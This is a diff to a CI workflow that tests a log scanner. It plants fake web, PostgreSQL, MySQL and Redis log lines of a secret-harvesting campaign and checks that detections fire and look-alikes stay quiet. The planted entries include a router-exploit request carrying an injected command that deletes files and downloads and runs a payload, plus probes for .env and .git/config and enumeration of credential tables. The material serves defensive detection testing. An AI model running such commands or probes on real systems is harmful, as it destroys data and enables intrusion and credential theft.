@@ -310,6 +310,21 @@ env:
     single word xiongmai
     @systemd/notify-
     .rdiag
+  # 1.7.1: the cloud secret harvester's form of 25 December, its two other names, the MVPower recorder exploit, and two of
+  # cozykoala's servers that have given orders since.
+  NEW_CHECKS_171: |
+    2 requests in the log carry the name W10Audit/1.0, from 2 addresses, 1 answered with success
+    1 requests in the log carry the name Kestrel/2.0, from 1 addresses
+    CVE-2016-20016 (MVPower video recorder): 1 requests in the log
+    pg171.log shows 1 times a list of all tables with LIMIT 100, followed by LIMIT 30
+    my171.log shows 2 times a list of all tables with LIMIT 100, followed by LIMIT 30
+    shows one client going through Redis databases 0, 1, 2 and 3 with SCAN 0 COUNT 100 and then asking INFO keyspace, 2 times
+  QUIET_171: |
+    carry the name W10Audit
+    carry the name Kestrel/2.0
+    CVE-2016-20016
+    followed by LIMIT 30
+    going through Redis databases
 jobs:
   windows:
     runs-on: windows-latest
@@ -994,6 +1009,161 @@ jobs:
             if ($miss.Count) { Write-Host "Missing under ${ps}: $($miss -join ' | ')"; exit 1 }
           }
           exit 0
+      - name: 1.7.1 checks fire and ordinary traffic stays quiet, Windows PowerShell 5.1 and PowerShell 7
+        shell: powershell
+        run: |
+          # As in the Linux and macOS job: look-alikes first, then the recorded statements.
+          $iis = "C:\inetpub\logs\LogFiles\W3SVC1"; $pg = "C:\Program Files\PostgreSQL\17\data\log"; $my = "C:\ProgramData\MySQL\MySQL Server 8.0\Data"; $rd = "C:\Program Files\Redis\Logs"
+          New-Item -ItemType Directory -Force $iis, $pg, $my, $rd | Out-Null
+          Set-Content "$iis\u_ex171.log" @(
+            '#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port cs-username c-ip cs(User-Agent) cs(Referer) sc-status sc-substatus sc-win32-status time-taken',
+            '2026-12-25 06:45:52 10.0.0.1 GET /shell theme=dark 443 - 198.51.100.20 Mozilla/5.0 - 200 0 0 5',
+            '2026-12-25 06:45:52 10.0.0.1 GET /docs/shell - 443 - 198.51.100.20 curl/8.5.0 - 200 0 0 5',
+            '2026-12-25 06:45:52 10.0.0.1 GET / - 443 - 198.51.100.21 Kestrel/2.0 - 200 0 0 5',
+            '2026-12-25 06:45:52 10.0.0.1 GET / - 443 - 198.51.100.21 W10AuditTool/3 - 200 0 0 5')
+          Set-Content "$pg\pg171.log" @(
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN (''pg_catalog'',''information_schema'') LIMIT 100',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."orders" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."user_sessions" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN (''pg_catalog'',''information_schema'') LIMIT 1000',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."payments" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN (''pg_catalog'',''information_schema'') LIMIT 100',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 300',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."payments" LIMIT 300',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30')
+          Set-Content "$rd\monitor171.log" @(
+            '1787639302.000000 [0 192.0.2.150:1] "SELECT" "0"',
+            '1787639302.000000 [0 192.0.2.150:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [0 192.0.2.150:1] "TYPE" "config:1"',
+            '1787639302.000000 [0 192.0.2.150:1] "GET" "config:1"',
+            '1787639302.000000 [0 192.0.2.150:1] "SELECT" "1"',
+            '1787639302.000000 [1 192.0.2.150:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [1 192.0.2.150:1] "TYPE" "config:1"',
+            '1787639302.000000 [1 192.0.2.150:1] "GET" "config:1"',
+            '1787639302.000000 [1 192.0.2.150:1] "INFO" "keyspace"',
+            '1787639302.000000 [0 192.0.2.151:1] "SELECT" "0"',
+            '1787639302.000000 [0 192.0.2.151:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [0 192.0.2.151:1] "TYPE" "config:1"',
+            '1787639302.000000 [0 192.0.2.151:1] "GET" "config:1"',
+            '1787639302.000000 [0 192.0.2.151:1] "SELECT" "1"',
+            '1787639302.000000 [1 192.0.2.151:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [1 192.0.2.151:1] "TYPE" "config:1"',
+            '1787639302.000000 [1 192.0.2.151:1] "GET" "config:1"',
+            '1787639302.000000 [1 192.0.2.151:1] "SELECT" "2"',
+            '1787639302.000000 [2 192.0.2.151:1] "SELECT" "3"',
+            '1787639302.000000 [3 192.0.2.151:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [3 192.0.2.151:1] "TYPE" "config:1"',
+            '1787639302.000000 [3 192.0.2.151:1] "GET" "config:1"',
+            '1787639302.000000 [3 192.0.2.151:1] "INFO" "keyspace"',
+            '1787639302.000000 [0 192.0.2.152:1] "SELECT" "1"',
+            '1787639302.000000 [1 192.0.2.152:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [1 192.0.2.152:1] "TYPE" "config:1"',
+            '1787639302.000000 [1 192.0.2.152:1] "GET" "config:1"',
+            '1787639302.000000 [1 192.0.2.152:1] "SELECT" "0"',
+            '1787639302.000000 [0 192.0.2.152:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [0 192.0.2.152:1] "TYPE" "config:1"',
+            '1787639302.000000 [0 192.0.2.152:1] "GET" "config:1"',
+            '1787639302.000000 [0 192.0.2.152:1] "SELECT" "2"',
+            '1787639302.000000 [2 192.0.2.152:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [2 192.0.2.152:1] "TYPE" "config:1"',
+            '1787639302.000000 [2 192.0.2.152:1] "GET" "config:1"',
+            '1787639302.000000 [2 192.0.2.152:1] "SELECT" "3"',
+            '1787639302.000000 [3 192.0.2.152:1] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [3 192.0.2.152:1] "TYPE" "config:1"',
+            '1787639302.000000 [3 192.0.2.152:1] "GET" "config:1"',
+            '1787639302.000000 [3 192.0.2.152:1] "INFO" "keyspace"',
+            '1787639302.000000 [0 192.0.2.153:1] "INFO" "keyspace"',
+            '1787639302.000000 [0 192.0.2.153:1] "SCAN" "0" "COUNT" "1000"',
+            '1787639302.000000 [0 192.0.2.154:1] "SELECT" "0"',
+            '1787639302.000000 [0 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"',
+            '1787639302.000000 [0 192.0.2.154:1] "TYPE" "config:1"',
+            '1787639302.000000 [0 192.0.2.154:1] "GET" "config:1"',
+            '1787639302.000000 [0 192.0.2.154:1] "SELECT" "1"',
+            '1787639302.000000 [1 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"',
+            '1787639302.000000 [1 192.0.2.154:1] "TYPE" "config:1"',
+            '1787639302.000000 [1 192.0.2.154:1] "GET" "config:1"',
+            '1787639302.000000 [1 192.0.2.154:1] "SELECT" "2"',
+            '1787639302.000000 [2 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"',
+            '1787639302.000000 [2 192.0.2.154:1] "TYPE" "config:1"',
+            '1787639302.000000 [2 192.0.2.154:1] "GET" "config:1"',
+            '1787639302.000000 [2 192.0.2.154:1] "SELECT" "3"',
+            '1787639302.000000 [3 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"',
+            '1787639302.000000 [3 192.0.2.154:1] "TYPE" "config:1"',
+            '1787639302.000000 [3 192.0.2.154:1] "GET" "config:1"',
+            '1787639302.000000 [3 192.0.2.154:1] "INFO" "keyspace"')
+          $quiet = @($env:QUIET_171 -split "`n" | Where-Object { $_ })
+          foreach ($ps in "powershell", "pwsh") {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File scanners\acidripp-scan.ps1 -Offline off -NoReport
+            if (-not ($out -match "^== Summary ==$")) { Write-Host "The scan did not finish under $ps."; exit 1 }
+            $bad = @($quiet | Where-Object { $out -match [Regex]::Escape($_) })
+            if ($bad.Count) { Write-Host "Found on ordinary traffic under ${ps}: $($bad -join ' | ')"; exit 1 }
+          }
+          Add-Content "$iis\u_ex171.log" @(
+            '2026-12-25 06:45:52 10.0.0.1 GET /standin171/.env - 443 - 192.0.2.140 Mozilla/5.0+(X11;+Linux+x86_64)+W10Audit/1.0 - 200 0 0 5',
+            '2026-12-25 06:45:52 10.0.0.1 GET /standin171/.git/config - 443 - 192.0.2.143 Mozilla/5.0+(X11;+Linux+x86_64)+W10Audit/1.0 - 404 0 0 5',
+            '2026-12-25 06:45:52 10.0.0.1 GET /standin171/.env - 443 - 192.0.2.144 Mozilla/5.0+(X11;+Linux+x86_64)+AppleWebKit/537.36+(KHTML,+like+Gecko)+Chrome/136.0.0.0+Safari/537.36+Kestrel/2.0 - 404 0 0 5',
+            '2026-12-25 06:45:52 10.0.0.1 GET /shell cd+/tmp;rm+-rf+*;wget+http://192.0.2.7/x;sh+x 443 - 192.0.2.145 Hello,+world - 404 0 0 5')
+          Add-Content "$pg\pg171.log" @(
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SET default_transaction_read_only TO ''on''',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN (''pg_catalog'',''information_schema'') LIMIT 100',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."payments" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."api_keys" LIMIT 30',
+            '2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."sessions" LIMIT 30')
+          Set-Content "$my\my171.log" @(
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN (''information_schema'',''mysql'',''performance_schema'',''sys'') LIMIT 100',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`users` LIMIT 30',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`payments` LIMIT 30',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`api_keys` LIMIT 30',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`sessions` LIMIT 30',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN (''information_schema'',''mysql'',''performance_schema'',''sys'') LIMIT 100',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`api_keys` LIMIT 30',
+            '2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`sessions` LIMIT 30')
+          Add-Content "$rd\monitor171.log" @(
+            '1787639302.000000 [0 192.0.2.141:40100] "SELECT" "0"',
+            '1787639302.000000 [0 192.0.2.142:40200] "SELECT" "0"',
+            '1787639302.000000 [0 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [0 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [0 192.0.2.141:40100] "TYPE" "config:1"',
+            '1787639302.000000 [0 192.0.2.142:40200] "TYPE" "config:1"',
+            '1787639302.000000 [0 192.0.2.141:40100] "GET" "config:1"',
+            '1787639302.000000 [0 192.0.2.142:40200] "GET" "config:1"',
+            '1787639302.000000 [0 192.0.2.141:40100] "SELECT" "1"',
+            '1787639302.000000 [0 192.0.2.142:40200] "SELECT" "1"',
+            '1787639302.000000 [1 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [1 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [1 192.0.2.141:40100] "TYPE" "config:1"',
+            '1787639302.000000 [1 192.0.2.142:40200] "TYPE" "config:1"',
+            '1787639302.000000 [1 192.0.2.141:40100] "GET" "config:1"',
+            '1787639302.000000 [1 192.0.2.142:40200] "GET" "config:1"',
+            '1787639302.000000 [1 192.0.2.141:40100] "SELECT" "2"',
+            '1787639302.000000 [1 192.0.2.142:40200] "SELECT" "2"',
+            '1787639302.000000 [2 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [2 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [2 192.0.2.141:40100] "TYPE" "config:1"',
+            '1787639302.000000 [2 192.0.2.142:40200] "TYPE" "config:1"',
+            '1787639302.000000 [2 192.0.2.141:40100] "GET" "config:1"',
+            '1787639302.000000 [2 192.0.2.142:40200] "GET" "config:1"',
+            '1787639302.000000 [2 192.0.2.141:40100] "SELECT" "3"',
+            '1787639302.000000 [2 192.0.2.142:40200] "SELECT" "3"',
+            '1787639302.000000 [3 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [3 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"',
+            '1787639302.000000 [3 192.0.2.141:40100] "TYPE" "config:1"',
+            '1787639302.000000 [3 192.0.2.142:40200] "TYPE" "config:1"',
+            '1787639302.000000 [3 192.0.2.141:40100] "GET" "config:1"',
+            '1787639302.000000 [3 192.0.2.142:40200] "GET" "config:1"',
+            '1787639302.000000 [3 192.0.2.141:40100] "INFO" "keyspace"',
+            '1787639302.000000 [3 192.0.2.142:40200] "INFO" "keyspace"')
+          foreach ($ps in "powershell", "pwsh") {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File scanners\acidripp-scan.ps1 -Offline off -NoReport
+            $out | Where-Object { $_ -match "carry the name|CVE-2016-20016|LIMIT 100|Redis databases" }
+            $miss = @($env:NEW_CHECKS_171 -split "`n" | Where-Object { $_ } | Where-Object { -not ($out -match [Regex]::Escape($_)) })
+            if ($miss.Count) { Write-Host "Missing under ${ps}: $($miss -join ' | ')"; exit 1 }
+          }
+          exit 0
   checksums:
     runs-on: ubuntu-latest
     steps:
@@ -1050,7 +1220,7 @@ jobs:
       - name: Clean machine, no 1.4.0 finding
         run: |
           out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
-          printf '%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" "$NEW_CHECKS_155" "$NEW_CHECKS_155_LINUX" "$NEW_CHECKS_156" "$NEW_CHECKS_156_LINUX" "$QUIET_160" "$QUIET_161" "$QUIET_170" | while IFS= read -r n; do
+          printf '%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" "$NEW_CHECKS_155" "$NEW_CHECKS_155_LINUX" "$NEW_CHECKS_156" "$NEW_CHECKS_156_LINUX" "$QUIET_160" "$QUIET_161" "$QUIET_170" "$QUIET_171" | while IFS= read -r n; do
             [ -n "$n" ] || continue
             [ "$n" = "WARN  Process" ] && continue   # too general for a clean-machine check; the planted run needs it
             printf '%s' "$out" | grep -q -F -- "$n" && { echo "Found on a clean machine: $n"; exit 1; }
@@ -1717,6 +1887,166 @@ jobs:
           check "$out" sh
           if [ "$(uname)" = Linux ]; then
             out="$(sudo env PATH="$T:$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off170 --no-report)"
+            check "$out" busybox
+          fi
+      - name: 1.7.1 checks fire, and ordinary traffic stays quiet
+        run: |
+          # Look-alikes first, none may count; then the same logs with the recorded statements, from documentation addresses.
+          sudo mkdir -p /var/log/nginx /var/log/mysql /var/log/postgresql /var/log/redis
+          sudo tee /var/log/nginx/access171.log >/dev/null <<'EOF'
+          198.51.100.20 - - [25/Dec/2026:06:45:52 +0000] "GET /shell?theme=dark HTTP/1.1" 200 10 "-" "Mozilla/5.0"
+          198.51.100.20 - - [25/Dec/2026:06:45:52 +0000] "GET /docs/shell HTTP/1.1" 200 10 "-" "curl/8.5.0"
+          198.51.100.21 - - [25/Dec/2026:06:45:52 +0000] "GET / HTTP/1.1" 200 10 "-" "Kestrel/2.0"
+          198.51.100.21 - - [25/Dec/2026:06:45:52 +0000] "GET / HTTP/1.1" 200 10 "-" "W10AuditTool/3"
+          EOF
+          sudo tee /var/log/postgresql/pg171.log >/dev/null <<'EOF'
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') LIMIT 100
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."orders" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."user_sessions" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') LIMIT 1000
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."payments" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') LIMIT 100
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 300
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."payments" LIMIT 300
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30
+          EOF
+          sudo tee /var/log/redis/monitor171.log >/dev/null <<'EOF'
+          1787639302.000000 [0 192.0.2.150:1] "SELECT" "0"
+          1787639302.000000 [0 192.0.2.150:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [0 192.0.2.150:1] "TYPE" "config:1"
+          1787639302.000000 [0 192.0.2.150:1] "GET" "config:1"
+          1787639302.000000 [0 192.0.2.150:1] "SELECT" "1"
+          1787639302.000000 [1 192.0.2.150:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [1 192.0.2.150:1] "TYPE" "config:1"
+          1787639302.000000 [1 192.0.2.150:1] "GET" "config:1"
+          1787639302.000000 [1 192.0.2.150:1] "INFO" "keyspace"
+          1787639302.000000 [0 192.0.2.151:1] "SELECT" "0"
+          1787639302.000000 [0 192.0.2.151:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [0 192.0.2.151:1] "TYPE" "config:1"
+          1787639302.000000 [0 192.0.2.151:1] "GET" "config:1"
+          1787639302.000000 [0 192.0.2.151:1] "SELECT" "1"
+          1787639302.000000 [1 192.0.2.151:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [1 192.0.2.151:1] "TYPE" "config:1"
+          1787639302.000000 [1 192.0.2.151:1] "GET" "config:1"
+          1787639302.000000 [1 192.0.2.151:1] "SELECT" "2"
+          1787639302.000000 [2 192.0.2.151:1] "SELECT" "3"
+          1787639302.000000 [3 192.0.2.151:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [3 192.0.2.151:1] "TYPE" "config:1"
+          1787639302.000000 [3 192.0.2.151:1] "GET" "config:1"
+          1787639302.000000 [3 192.0.2.151:1] "INFO" "keyspace"
+          1787639302.000000 [0 192.0.2.152:1] "SELECT" "1"
+          1787639302.000000 [1 192.0.2.152:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [1 192.0.2.152:1] "TYPE" "config:1"
+          1787639302.000000 [1 192.0.2.152:1] "GET" "config:1"
+          1787639302.000000 [1 192.0.2.152:1] "SELECT" "0"
+          1787639302.000000 [0 192.0.2.152:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [0 192.0.2.152:1] "TYPE" "config:1"
+          1787639302.000000 [0 192.0.2.152:1] "GET" "config:1"
+          1787639302.000000 [0 192.0.2.152:1] "SELECT" "2"
+          1787639302.000000 [2 192.0.2.152:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [2 192.0.2.152:1] "TYPE" "config:1"
+          1787639302.000000 [2 192.0.2.152:1] "GET" "config:1"
+          1787639302.000000 [2 192.0.2.152:1] "SELECT" "3"
+          1787639302.000000 [3 192.0.2.152:1] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [3 192.0.2.152:1] "TYPE" "config:1"
+          1787639302.000000 [3 192.0.2.152:1] "GET" "config:1"
+          1787639302.000000 [3 192.0.2.152:1] "INFO" "keyspace"
+          1787639302.000000 [0 192.0.2.153:1] "INFO" "keyspace"
+          1787639302.000000 [0 192.0.2.153:1] "SCAN" "0" "COUNT" "1000"
+          1787639302.000000 [0 192.0.2.154:1] "SELECT" "0"
+          1787639302.000000 [0 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"
+          1787639302.000000 [0 192.0.2.154:1] "TYPE" "config:1"
+          1787639302.000000 [0 192.0.2.154:1] "GET" "config:1"
+          1787639302.000000 [0 192.0.2.154:1] "SELECT" "1"
+          1787639302.000000 [1 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"
+          1787639302.000000 [1 192.0.2.154:1] "TYPE" "config:1"
+          1787639302.000000 [1 192.0.2.154:1] "GET" "config:1"
+          1787639302.000000 [1 192.0.2.154:1] "SELECT" "2"
+          1787639302.000000 [2 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"
+          1787639302.000000 [2 192.0.2.154:1] "TYPE" "config:1"
+          1787639302.000000 [2 192.0.2.154:1] "GET" "config:1"
+          1787639302.000000 [2 192.0.2.154:1] "SELECT" "3"
+          1787639302.000000 [3 192.0.2.154:1] "SCAN" "0" "COUNT" "1000"
+          1787639302.000000 [3 192.0.2.154:1] "TYPE" "config:1"
+          1787639302.000000 [3 192.0.2.154:1] "GET" "config:1"
+          1787639302.000000 [3 192.0.2.154:1] "INFO" "keyspace"
+          EOF
+          out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
+          printf '%s\n' "$out" | grep -q -x '== Summary ==' || { echo "The scan did not finish."; exit 1; }
+          printf '%s\n' "$QUIET_171" | while IFS= read -r n; do
+            [ -n "$n" ] || continue
+            printf '%s' "$out" | grep -F -- "$n" && { echo "Found on ordinary traffic: $n"; exit 1; }
+            true
+          done
+          sudo tee -a /var/log/nginx/access171.log >/dev/null <<'EOF'
+          192.0.2.140 - - [25/Dec/2026:06:45:52 +0000] "GET /standin171/.env HTTP/1.1" 200 10 "-" "Mozilla/5.0 (X11; Linux x86_64) W10Audit/1.0"
+          192.0.2.143 - - [25/Dec/2026:06:45:52 +0000] "GET /standin171/.git/config HTTP/1.1" 404 10 "-" "Mozilla/5.0 (X11; Linux x86_64) W10Audit/1.0"
+          192.0.2.144 - - [25/Dec/2026:06:45:52 +0000] "GET /standin171/.env HTTP/1.1" 404 10 "-" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36 Kestrel/2.0"
+          192.0.2.145 - - [25/Dec/2026:06:45:52 +0000] "GET /shell?cd+/tmp;rm+-rf+*;wget+http://192.0.2.7/x;sh+x HTTP/1.1" 404 10 "-" "Hello, world"
+          EOF
+          sudo tee -a /var/log/postgresql/pg171.log >/dev/null <<'EOF'
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SET default_transaction_read_only TO 'on'
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('pg_catalog','information_schema') LIMIT 100
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."users" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."payments" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."api_keys" LIMIT 30
+          2026-12-25 06:28:20.330 UTC [4242] app@app LOG:  statement: SELECT * FROM "public"."sessions" LIMIT 30
+          EOF
+          sudo tee /var/log/mysql/my171.log >/dev/null <<'EOF'
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('information_schema','mysql','performance_schema','sys') LIMIT 100
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`users` LIMIT 30
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`payments` LIMIT 30
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`api_keys` LIMIT 30
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`sessions` LIMIT 30
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('information_schema','mysql','performance_schema','sys') LIMIT 100
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`api_keys` LIMIT 30
+          2026-12-25T06:28:20.100000Z	   12 Query	SELECT * FROM `app`.`sessions` LIMIT 30
+          EOF
+          sudo tee -a /var/log/redis/monitor171.log >/dev/null <<'EOF'
+          1787639302.000000 [0 192.0.2.141:40100] "SELECT" "0"
+          1787639302.000000 [0 192.0.2.142:40200] "SELECT" "0"
+          1787639302.000000 [0 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [0 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [0 192.0.2.141:40100] "TYPE" "config:1"
+          1787639302.000000 [0 192.0.2.142:40200] "TYPE" "config:1"
+          1787639302.000000 [0 192.0.2.141:40100] "GET" "config:1"
+          1787639302.000000 [0 192.0.2.142:40200] "GET" "config:1"
+          1787639302.000000 [0 192.0.2.141:40100] "SELECT" "1"
+          1787639302.000000 [0 192.0.2.142:40200] "SELECT" "1"
+          1787639302.000000 [1 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [1 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [1 192.0.2.141:40100] "TYPE" "config:1"
+          1787639302.000000 [1 192.0.2.142:40200] "TYPE" "config:1"
+          1787639302.000000 [1 192.0.2.141:40100] "GET" "config:1"
+          1787639302.000000 [1 192.0.2.142:40200] "GET" "config:1"
+          1787639302.000000 [1 192.0.2.141:40100] "SELECT" "2"
+          1787639302.000000 [1 192.0.2.142:40200] "SELECT" "2"
+          1787639302.000000 [2 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [2 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [2 192.0.2.141:40100] "TYPE" "config:1"
+          1787639302.000000 [2 192.0.2.142:40200] "TYPE" "config:1"
+          1787639302.000000 [2 192.0.2.141:40100] "GET" "config:1"
+          1787639302.000000 [2 192.0.2.142:40200] "GET" "config:1"
+          1787639302.000000 [2 192.0.2.141:40100] "SELECT" "3"
+          1787639302.000000 [2 192.0.2.142:40200] "SELECT" "3"
+          1787639302.000000 [3 192.0.2.141:40100] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [3 192.0.2.142:40200] "SCAN" "0" "COUNT" "100"
+          1787639302.000000 [3 192.0.2.141:40100] "TYPE" "config:1"
+          1787639302.000000 [3 192.0.2.142:40200] "TYPE" "config:1"
+          1787639302.000000 [3 192.0.2.141:40100] "GET" "config:1"
+          1787639302.000000 [3 192.0.2.142:40200] "GET" "config:1"
+          1787639302.000000 [3 192.0.2.141:40100] "INFO" "keyspace"
+          1787639302.000000 [3 192.0.2.142:40200] "INFO" "keyspace"
+          EOF
+          check() { printf '%s\n' "$NEW_CHECKS_171" | while IFS= read -r n; do [ -n "$n" ] || continue; printf '%s' "$1" | grep -q -F -- "$n" || { echo "Missing ($2): $n"; exit 1; }; done; }
+          out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
+          printf '%s\n' "$out" | grep -E 'carry the name|CVE-2016-20016|LIMIT 100|Redis databases' || true
+          check "$out" sh
+          if [ "$(uname)" = Linux ]; then
